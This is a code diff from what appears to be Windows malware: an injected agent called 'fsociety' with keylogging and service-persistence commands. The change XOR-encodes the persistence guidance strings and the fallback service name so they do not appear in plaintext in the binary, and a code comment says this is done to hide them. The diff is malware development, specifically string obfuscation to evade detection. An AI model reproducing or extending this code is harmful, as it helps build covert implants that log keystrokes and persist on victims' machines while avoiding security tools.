@@ -339,17 +339,42 @@ static bool fs_recv_line(SOCKET socket_handle, char *buffer, size_t buffer_len) 
  * Persistence is installed by the elevated loader (fs_loader_run), not from
  * the injected agent: the runas/UAC elevation path blocks from a reflectively
  * mapped thread (#9). These commands only report that fact and return at once.
+ * The guidance text is XOR-encoded so "fsociety.exe"/"persist" stay out of the
+ * clear in the binary.
  */
+static const unsigned char FS_MSG_KEY[] = {0x5A};
+static const unsigned char FS_MSG_SVC_PERSIST[68] = {
+    0x01, 0x3C, 0x33, 0x2C, 0x3F, 0x34, 0x33, 0x34,
+    0x3F, 0x07, 0x7A, 0x29, 0x2C, 0x39, 0x05, 0x33,
+    0x34, 0x29, 0x2E, 0x3B, 0x36, 0x36, 0x7A, 0x28,
+    0x39, 0x67, 0x77, 0x6B, 0x7A, 0x72, 0x28, 0x2F,
+    0x34, 0x7A, 0x3C, 0x29, 0x35, 0x39, 0x33, 0x3F,
+    0x2E, 0x23, 0x74, 0x3F, 0x22, 0x3F, 0x7A, 0x3F,
+    0x36, 0x3F, 0x2C, 0x3B, 0x2E, 0x3F, 0x3E, 0x7A,
+    0x2E, 0x35, 0x7A, 0x2A, 0x3F, 0x28, 0x29, 0x33,
+    0x29, 0x2E, 0x73, 0x50
+};
+static const unsigned char FS_MSG_SVC_UNPERSIST[62] = {
+    0x01, 0x3C, 0x33, 0x2C, 0x3F, 0x34, 0x33, 0x34,
+    0x3F, 0x07, 0x7A, 0x29, 0x2C, 0x39, 0x05, 0x2F,
+    0x34, 0x33, 0x34, 0x29, 0x2E, 0x3B, 0x36, 0x36,
+    0x7A, 0x28, 0x39, 0x67, 0x77, 0x6B, 0x7A, 0x72,
+    0x28, 0x2F, 0x34, 0x7A, 0x77, 0x77, 0x29, 0x2C,
+    0x39, 0x77, 0x2F, 0x34, 0x2A, 0x3F, 0x28, 0x29,
+    0x33, 0x29, 0x2E, 0x7A, 0x3F, 0x36, 0x3F, 0x2C,
+    0x3B, 0x2E, 0x3F, 0x3E, 0x73, 0x50
+};
+
 static void fs_cmd_svc_persist(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
     (void)ctx;
-    (void)snprintf(output, output_len,
-                   "[fivenine] svc_install rc=-1 (run fsociety.exe elevated to persist)\n");
+    (void)wr_decode_string(output, output_len, FS_MSG_SVC_PERSIST,
+                           sizeof(FS_MSG_SVC_PERSIST), FS_MSG_KEY, sizeof(FS_MSG_KEY));
 }
 
 static void fs_cmd_svc_unpersist(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
     (void)ctx;
-    (void)snprintf(output, output_len,
-                   "[fivenine] svc_uninstall rc=-1 (run --svc-unpersist elevated)\n");
+    (void)wr_decode_string(output, output_len, FS_MSG_SVC_UNPERSIST,
+                           sizeof(FS_MSG_SVC_UNPERSIST), FS_MSG_KEY, sizeof(FS_MSG_KEY));
 }
 
 static void fs_cmd_keylog(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
@@ -877,9 +902,16 @@ static DWORD WINAPI fs_service_control(DWORD control, DWORD event_type, LPVOID c
 }
 
 __declspec(dllexport) void WINAPI ServiceMain(DWORD argc, LPSTR *argv) {
+    /* Fallback service name (XOR-encoded); the SCM passes the real one. */
+    static const unsigned char FS_SVC_NAME[11] = {
+        0x3C, 0x29, 0x35, 0x39, 0x33, 0x3F, 0x2E, 0x23, 0x09, 0x2C, 0x39
+    };
+    char fallback_name[16] = {0};
+    (void)wr_decode_string(fallback_name, sizeof(fallback_name), FS_SVC_NAME,
+                           sizeof(FS_SVC_NAME), FS_MSG_KEY, sizeof(FS_MSG_KEY));
     const char *service_name = (argc > 0U && argv != NULL && argv[0] != NULL && argv[0][0] != '\0')
                                    ? argv[0]
-                                   : "fsocietySvc";
+                                   : fallback_name;
 
     fs_service_state_s state = {0};
     state.stop_event = CreateEventA(NULL, TRUE, FALSE, NULL);
